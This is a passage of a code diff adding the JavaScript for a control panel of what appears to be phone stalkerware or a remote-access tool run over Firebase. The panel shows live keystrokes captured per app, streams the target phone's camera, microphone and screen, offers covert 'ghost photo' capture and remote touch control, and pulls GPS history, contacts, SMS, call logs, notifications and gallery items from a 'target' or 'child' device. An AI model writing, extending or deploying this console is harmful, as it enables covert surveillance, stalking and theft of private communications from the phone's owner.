+        sendCommand("keylogger", { enabled: false });
+      }
+      currentView = null;
+      document.getElementById("featureViewer").classList.add("hidden");
+    }
+
+    function refreshCurrentView() {
+      if (!currentView) return;
+      if (currentView === "keylogger") sendCommand("keylogger", { enabled: true, history: true });
+      else if (currentView === "contacts") sendCommand("fetch_contacts");
+      else if (currentView === "messages") sendCommand("fetch_sms");
+      else if (currentView === "calls") sendCommand("fetch_calls");
+      else if (currentView === "location") sendCommand("live_location", { enabled: true });
+      else if (currentView === "notifications") sendCommand("notifications_feed");
+      else if (currentView === "ghost_photo") sendCommand("ghost_photo", { facing: cameraFacing });
+      syncFirebaseState();
+      renderCurrentView();
+    }
+
+    function extractMatchingEvents(keywordList) {
+      const events = Array.isArray(latestStateCache.events) ? latestStateCache.events : [];
+      return events.filter((ev) => {
+        const t = String(ev.type || "").toLowerCase();
+        const s = String(ev.summary || "").toLowerCase();
+        return keywordList.some((k) => t.includes(k) || s.includes(k));
+      }).slice().reverse();
+    }
+
+    function parseKeylogEntry(ev) {
+      let appName = ev.app || ev.pkg || "";
+      let typedText = ev.text || ev.summary || "";
+      const raw = String(ev.summary || "");
+
+      if (!appName && raw.includes("[") && raw.includes("]")) {
+        const start = raw.indexOf("[") + 1;
+        const end = raw.indexOf("]", start);
+        if (end > start) {
+          appName = raw.slice(start, end).trim();
+          typedText = raw.slice(end + 1).replace(/^[:\-\s]+/, "").trim() || raw;
+        }
+      }
+      if (!appName) appName = "System / Keyboard";
+      return {
+        appName,
+        typedText,
+        timeStr: new Date(ev.ts || Date.now()).toLocaleTimeString()
+      };
+    }
+
+    function extractGoogleMapsUrl(text) {
+      const str = String(text || "");
+      const urlMatch = str.match(/https?:\/\/(?:www\.)?(?:google\.[a-z.]+\/maps|maps\.google\.[a-z.]+|goo\.gl\/maps|maps\.app\.goo\.gl)[^\s"'<>)]*/i);
+      if (urlMatch) return urlMatch[0];
+
+      const coordMatch = str.match(/(-?\d{1,2}\.\d+)\s*,\s*(-?\d{1,3}\.\d+)/);
+      if (coordMatch) {
+        return `https://www.google.com/maps?q=${coordMatch[1]},${coordMatch[2]}`;
+      }
+      return null;
+    }
+
+    function renderCurrentView() {
+      if (!currentView) return;
+      const titleEl = document.getElementById("viewerTitle");
+      const badgeEl = document.getElementById("viewerBadge");
+      const bodyEl = document.getElementById("viewerBody");
+      const ctrlEl = document.getElementById("viewerControls");
+
+      const camB64 = latestStateCache.latestCameraB64;
+      const scrB64 = latestStateCache.latestScreenB64;
+
+      if (currentView === "keylogger") {
+        titleEl.textContent = "Keylogger";
+        badgeEl.textContent = "● LIVE KEYLOG";
+        const logs = extractMatchingEvents(["keylog", "keystroke", "typed", "key_event"]);
+        const latestLog = logs.length > 0 ? parseKeylogEntry(logs[0]) : null;
+
+        bodyEl.innerHTML = `
+          <div class="map-card" style="background:#17131d;border-color:#3a233b;">
+            <div style="font-size:12px;color:#f472b6;font-weight:700;">Live Typing Stream</div>
+            ${latestLog ? `
+              <span class="keylog-app-badge">📱 ${latestLog.appName}</span>
+              <div class="keylog-text">${latestLog.typedText}</div>
+              <div class="list-sub">Updated: ${latestLog.timeStr}</div>
+            ` : `
+              <div class="list-sub">Waiting for live keystrokes from device... Enable Accessibility & type on child phone.</div>
+            `}
+          </div>
+          <input id="viewerSearch" type="text" class="search-box" placeholder="Filter by app or typed text..." oninput="filterListCards(this.value)" />
+          <div style="font-size:12px;font-weight:700;color:#9ca3af;">Recorded Keystrokes (History + Live)</div>
+          <div id="listCardsWrap" style="display:flex;flex-direction:column;gap:8px;">
+            ${logs.length ? logs.map((ev) => {
+              const entry = parseKeylogEntry(ev);
+              return `
+                <div class="list-card searchable-item">
+                  <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;">
+                    <span class="keylog-app-badge">${entry.appName}</span>
+                    <span class="list-sub">${entry.timeStr}</span>
+                  </div>
+                  <div class="keylog-text">${entry.typedText}</div>
+                </div>
+              `;
+            }).join("") : `
+              <div class="list-card">
+                <div class="list-title">No keystrokes captured yet</div>
+                <div class="list-sub">Type on the target device to see app name & text here.</div>
+              </div>
+            `}
+          </div>
+        `;
+        ctrlEl.innerHTML = `
+          <button class="primary-pill-btn" onclick="sendCommand('keylogger', { enabled: true, history: true })">Sync Now</button>
+          <button class="primary-pill-btn" style="background:#374151;" onclick="closeFeatureView()">Close</button>
+        `;
+        return;
+      }
+
+      if (currentView === "live_camera") {
+        titleEl.textContent = "Live Camera";
+        badgeEl.textContent = "● LIVE";
+        bodyEl.innerHTML = `
+          <div class="stream-stage">
+            ${camB64
+              ? `<img src="data:image/jpeg;base64,${camB64}" alt="Live Camera Feed" />`
+              : `<div class="stage-placeholder">Waiting for live camera frames from device...</div>`
+            }
+          </div>
+          <div class="list-card">
+            <div class="list-title">Camera Facing: ${cameraFacing.toUpperCase()}</div>
+            <div class="list-sub">Audio Speaker: ${speakerOn ? "ON" : "OFF"} · Device: ${activeDeviceId}</div>
+          </div>
+        `;
+        ctrlEl.innerHTML = `
+          <button class="ctrl-action" onclick="cameraFacing = (cameraFacing === 'front' ? 'back' : 'front'); sendCommand('switch_camera', { facing: cameraFacing }); renderCurrentView();">
+            <span class="ctrl-bubble">🔄</span><span>Flip</span>
+          </button>
+          <button class="ctrl-action" onclick="speakerOn = !speakerOn; sendCommand('set_speaker', { enabled: speakerOn }); renderCurrentView();">
+            <span class="ctrl-bubble ${speakerOn ? 'active-blue' : ''}">🔊</span><span>Speaker</span>
+          </button>
+          <button class="ctrl-action" onclick="closeFeatureView()">
+            <span class="ctrl-bubble stop-red">📞</span><span>End</span>
+          </button>
+        `;
+        return;
+      }
+
+      if (currentView === "live_audio") {
+        titleEl.textContent = "Live Audio";
+        badgeEl.textContent = mutedOn ? "MUTED" : "● LIVE";
+        bodyEl.innerHTML = `
+          <div class="stream-stage">
+            <div class="audio-ring">🎙️</div>
+            <div class="audio-bars">${mutedOn ? "---- MUTED ----" : "- - - ● - - - ● - - -"}</div>
+            <div class="stage-placeholder">Streaming live microphone telemetry to Firebase...</div>
+          </div>
+        `;
+        ctrlEl.innerHTML = `
+          <button class="ctrl-action" onclick="mutedOn = !mutedOn; sendCommand('set_mute', { muted: mutedOn }); renderCurrentView();">
+            <span class="ctrl-bubble ${mutedOn ? 'active-green' : ''}">🎤</span><span>${mutedOn ? "Unmute" : "Mute"}</span>
+          </button>
+          <button class="ctrl-action" onclick="speakerOn = !speakerOn; sendCommand('set_speaker', { enabled: speakerOn }); renderCurrentView();">
+            <span class="ctrl-bubble ${speakerOn ? 'active-blue' : ''}">🔊</span><span>Speaker</span>
+          </button>
+          <button class="ctrl-action" onclick="closeFeatureView()">
+            <span class="ctrl-bubble stop-red">📞</span><span>End</span>
+          </button>
+        `;
+        return;
+      }
+
+      if (currentView === "ghost_photo") {
+        titleEl.textContent = `Ghost Photo - ${cameraFacing === "front" ? "Front" : "Back"}`;
+        badgeEl.textContent = "CAPTURE";
+        bodyEl.innerHTML = `
+          <div class="stream-stage">
+            ${camB64
+              ? `<img style="transform: rotate(${ghostRotation}deg);" src="data:image/jpeg;base64,${camB64}" alt="Ghost Photo" />`
+              : `<div class="stage-placeholder">Requesting photo capture from target device...</div>`
+            }
+          </div>
+        `;
+        ctrlEl.innerHTML = `
+          <button class="ctrl-action" onclick="closeFeatureView()">
+            <span class="ctrl-bubble">‹</span><span>Back</span>
+          </button>
+          <button class="ctrl-action" onclick="ghostRotation = (ghostRotation + 90) % 360; renderCurrentView();">
+            <span class="ctrl-bubble active-blue">↻</span><span>Rotate</span>
+          </button>
+          <button class="ctrl-action" onclick="sendCommand('ghost_photo', { facing: cameraFacing });">
+            <span class="ctrl-bubble">↺</span><span>Retake</span>
+          </button>
+          <button class="ctrl-action" onclick="cameraFacing = (cameraFacing === 'front' ? 'back' : 'front'); sendCommand('ghost_photo', { facing: cameraFacing }); renderCurrentView();">
+            <span class="ctrl-bubble active-green">📷</span><span>${cameraFacing === "front" ? "Front" : "Back"}</span>
+          </button>
+        `;
+        return;
+      }
+
+      if (currentView === "screen_live") {
+        titleEl.textContent = "Screen Live";
+        badgeEl.textContent = touchEnabled ? "● TOUCH & SWIPE READY" : "● SCREEN LIVE";
+        bodyEl.innerHTML = `
+          <div id="screenStage" class="stream-stage" onpointerdown="onScreenPointerDown(event)" onpointerup="onScreenPointerUp(event)">
+            ${scrB64
+              ? `<img src="data:image/jpeg;base64,${scrB64}" alt="Screen Live Feed" />`
+              : `<div class="stage-placeholder">Waiting for live screen frames...</div>`
+            }
+          </div>
+          <div class="list-sub" style="text-align:center;">
+            ${touchEnabled ? "Tap or drag/swipe on frame to control target screen" : "Touch is OFF — tap 'Touch On' below to enable"}
+          </div>
+        `;
+        ctrlEl.innerHTML = `
+          <button class="ctrl-action" onclick="sendCommand('nav_back')">
+            <span class="ctrl-bubble">‹</span><span>Back</span>
+          </button>
+          <button class="ctrl-action" onclick="sendCommand('nav_home')">
+            <span class="ctrl-bubble">⌂</span><span>Home</span>
+          </button>
+          <button class="ctrl-action" onclick="sendCommand('nav_recents')">
+            <span class="ctrl-bubble">▤</span><span>Recents</span>
+          </button>
+          <button class="ctrl-action" onclick="touchEnabled = !touchEnabled; sendCommand('toggle_touch', { enabled: touchEnabled }); renderCurrentView();">
+            <span class="ctrl-bubble ${touchEnabled ? 'active-blue' : ''}">☝</span><span>Touch ${touchEnabled ? "On" : "Off"}</span>
+          </button>
+          <button class="ctrl-action" onclick="screenAudioOn = !screenAudioOn; sendCommand('toggle_screen_audio', { enabled: screenAudioOn }); renderCurrentView();">
+            <span class="ctrl-bubble ${screenAudioOn ? 'active-green' : ''}">🎙</span><span>Audio ${screenAudioOn ? "On" : "Off"}</span>
+          </button>
+          <button class="ctrl-action" onclick="closeFeatureView()">
+            <span class="ctrl-bubble stop-red">■</span><span>Stop</span>
+          </button>
+        `;
+        return;
+      }
+
+      if (currentView === "location") {
+        titleEl.textContent = "Location";
+        badgeEl.textContent = "GPS";
+        const locEvents = extractMatchingEvents(["location", "lat", "lng", "gps"]);
+        const latestSummary = locEvents.length > 0
+          ? locEvents[0].summary
+          : "Awaiting GPS coordinates from device...";
+        const latestMapUrl = locEvents.length > 0
+          ? (locEvents[0].gmapUrl || extractGoogleMapsUrl(latestSummary))
+          : null;
+
+        bodyEl.innerHTML = `
+          <div class="map-card">
+            <div style="font-size:12px;color:#86efac;font-weight:700;">Latest Location</div>
+            <div class="map-coords">${latestSummary}</div>
+            <div style="display:flex;flex-wrap:wrap;gap:8px;margin-top:4px;">
+              <button class="primary-pill-btn" onclick="sendCommand('live_location', { enabled: true })">Request Fix</button>
+              ${latestMapUrl
+                ? `<a class="gmap-link-btn" href="${latestMapUrl}" target="_blank" rel="noopener noreferrer">🗺 Open in Google Maps</a>`
+                : ""
+              }
+            </div>
+          </div>
+          <div style="font-size:12px;font-weight:700;color:#9ca3af;">Location History</div>
+          ${locEvents.length ? locEvents.map((e) => {
+            const mapUrl = e.gmapUrl || extractGoogleMapsUrl(e.summary);
+            return `
+              <div class="list-card">
+                <div class="list-title">${e.summary}</div>
+                <div class="list-sub">${new Date(e.ts || Date.now()).toLocaleString()}</div>
+                ${mapUrl
+                  ? `<a class="gmap-link-btn" style="padding:6px 12px;font-size:12px;margin-top:4px;" href="${mapUrl}" target="_blank" rel="noopener noreferrer">📍 Open Google Map</a>`
+                  : ""
+                }
+              </div>
+            `;
+          }).join("") : `<div class="list-card"><div class="list-sub">No location history entries yet.</div></div>`}
+        `;
+        ctrlEl.innerHTML = `<button class="primary-pill-btn" onclick="closeFeatureView()">Close Location</button>`;
+        return;
+      }
+
+      const configMap = {
+        contacts: { title: "Contacts", badge: "DIR", keys: ["contact", "phone", "+91"] },
+        messages: { title: "Messages", badge: "SMS", keys: ["sms", "message", "msg"] },
+        calls: { title: "Call Logs", badge: "CALLS", keys: ["call", "outgoing", "incoming", "missed"] },
+        notifications: { title: "Notifications", badge: "ALERTS", keys: ["notif", "notification"] },
+        gallery: { title: "Gallery", badge: "MEDIA", keys: ["gallery", "photo", "image", "media"] }
+      };
+      const cfg = configMap[currentView] || { title: "Data", badge: "SYNC", keys: [currentView] };
+      titleEl.textContent = cfg.title;
+      badgeEl.textContent = cfg.badge;
+
+      const items = extractMatchingEvents(cfg.keys);
+      bodyEl.innerHTML = `
+        <input id="viewerSearch" type="text" class="search-box" placeholder="Search ${cfg.title.toLowerCase()}..." oninput="filterListCards(this.value)" />
+        <div id="listCardsWrap" style="display:flex;flex-direction:column;gap:8px;">
+          ${items.length ? items.map((it) => `
+            <div class="list-card searchable-item">
+              <div class="list-title">${it.summary}</div>
+              <div class="list-sub">${String(it.type || "").toUpperCase()} · ${new Date(it.ts || Date.now()).toLocaleTimeString()}</div>
+            </div>
+          `).join("") : `
+            <div class="list-card">
+              <div class="list-title">No ${cfg.title} received yet</div>
+              <div class="list-sub">Command sent via Firebase RTDB. Payloads will appear here automatically.</div>
+            </div>
+          `}
+        </div>
+      `;
+      ctrlEl.innerHTML = `<button class="primary-pill-btn" onclick="closeFeatureView()">Back to Console</button>`;
+    }
+
+    function filterListCards(query) {
+      const q = query.trim().toLowerCase();
+      document.querySelectorAll(".searchable-item").forEach((el) => {
+        el.classList.toggle("hidden", q && !el.textContent.toLowerCase().includes(q));
+      });
+    }
+
+    async function syncFirebaseState() {
+      try {
+        const res = await fetch(`${FIREBASE_DB_URL}/devices/${encodeURIComponent(activeDeviceId)}.json`);
+        if (!res.ok) return;
+        const dev = await res.json();
+        if (!dev) return;
+
+        if (dev.telemetry) {
+          latestStateCache.telemetry = dev.telemetry;
+          if (dev.telemetry.model) document.getElementById("metaModel").textContent = dev.telemetry.model;
+          if (dev.telemetry.battery) document.getElementById("metaBattery").textContent = dev.telemetry.battery;
+          if (dev.telemetry.network) document.getElementById("metaNetwork").textContent = dev.telemetry.network;
+          if (dev.telemetry.sim1) document.getElementById("metaSim").textContent = dev.telemetry.sim1;
+          if (dev.telemetry.os) document.getElementById("metaOs").textContent = dev.telemetry.os;
+          if (dev.telemetry.lastSeen) {
+            document.getElementById("lastSeenText").textContent =
+              "Last seen: " + new Date(dev.telemetry.lastSeen).toLocaleTimeString();
+          }
+        }
+
+        if (dev.latestCameraB64) latestStateCache.latestCameraB64 = dev.latestCameraB64;
+        if (dev.latestScreenB64) latestStateCache.latestScreenB64 = dev.latestScreenB64;
+
+        if (dev.events && typeof dev.events === "object") {
+          const entries = Object.entries(dev.events).map(([k, v]) => ({ _key: k, ...v }));
+          entries.sort((a, b) => (a.ts || 0) - (b.ts || 0));
+          latestStateCache.events = entries;
+
+          entries.forEach((ev) => {
+            if (!seenEventKeys.has(ev._key)) {
+              seenEventKeys.add(ev._key);
+              logAction(`[${String(ev.type || "EVENT").toUpperCase()}] ${ev.summary || ""}`);
+            }
+          });
+        }
+
+        if (currentView) {
+          renderCurrentView();
+        }
+      } catch (_) {}
+    }
+
+    updateSliderVisual(document.getElementById("brightnessSlider"), "brightnessVal");
+    updateSliderVisual(document.getElementById("volumeSlider"), "volumeVal");
+    setInterval(syncFirebaseState, 700);
+    syncFirebaseState();
+  </script>
+</body>
+</html>
